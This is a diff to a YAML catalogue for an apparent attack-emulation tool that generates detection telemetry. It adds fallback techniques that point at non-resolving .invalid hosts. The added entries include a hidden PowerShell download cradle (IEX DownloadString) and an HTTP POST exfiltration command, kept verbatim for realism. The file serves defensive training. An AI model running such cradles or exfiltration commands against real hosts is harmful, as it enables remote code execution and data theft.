@@ -14,7 +14,9 @@
 #   @@hex@@   random 8-hex token, e.g. 3fa9c01d            (fixed per technique instance)
 #   @@sink@@  sink base URL, e.g. http://10.0.0.5:8000/sink
 #
-# Optional fields: repeat / repeat_interval (beacon-style), channels (restrict), ok_exit_codes.
+# Optional fields: repeat / repeat_interval (beacon-style), channels (restrict), ok_exit_codes,
+# fallback (the technique to use instead when the target can't reach the sink; it must not use
+# @@sink@@ itself) and fallback_only (only ever used as someone's fallback).
 # Keep command lines exactly as written: realism depends on them.
 
 # ---------------------------------------------------------------- execution
@@ -48,6 +50,22 @@
   modifies_system: false
   loudness: 3
   weight: 3
+  fallback: exec-ps-cradle-invalid
+
+- id: exec-ps-cradle-invalid
+  name: PowerShell download cradle (.invalid host)
+  attack_id: T1105
+  tactic: execution
+  shell: cmd
+  # Same command line and script-block telemetry as the in-lab cradle; the download itself fails
+  # (a .invalid name never resolves), so nothing is fetched or run.
+  command: >-
+    powershell.exe -NoP -W Hidden -C "IEX (New-Object Net.WebClient).DownloadString('http://stage-@@name@@.invalid/@@hex@@.ps1')"
+  modifies_system: false
+  loudness: 3
+  weight: 3
+  ok_exit_codes: [0, 1]
+  fallback_only: true
 
 - id: exec-cim-process
   name: WMI process creation via CIM
@@ -314,6 +332,7 @@
   weight: 4
   repeat: [4, 8]
   repeat_interval: [30, 90]
+  fallback: c2-dns-beacon
 
 - id: c2-dns-beacon
   name: DNS beacon (.invalid)
@@ -360,6 +379,20 @@
   modifies_system: false
   loudness: 2
   weight: 3
+  fallback: exfil-http-post-invalid
+
+- id: exfil-http-post-invalid
+  name: Exfiltrate data over HTTP POST (.invalid host)
+  attack_id: T1041
+  tactic: exfiltration
+  shell: powershell
+  # The same staging and upload attempt as exfil-http-post; the POST fails at name resolution.
+  command: "$f = Join-Path $env:TEMP '@@name@@.bin'; try { $b = New-Object byte[] 4096; (New-Object Random).NextBytes($b); [IO.File]::WriteAllBytes($f, $b); Invoke-WebRequest -Uri 'http://exfil-@@name@@.invalid/up/@@hex@@' -Method Post -InFile $f -ContentType 'application/octet-stream' -UseBasicParsing -TimeoutSec 15 | Out-Null } catch { } finally { Remove-Item -Path $f -Force -ErrorAction SilentlyContinue }"
+  modifies_system: false
+  loudness: 2
+  weight: 3
+  ok_exit_codes: [0, 1]
+  fallback_only: true
 
 # ---------------------------------------------------------------- benign noise
 # Overlap with attack commands (ipconfig, tasklist) is deliberate: analysts must use context.
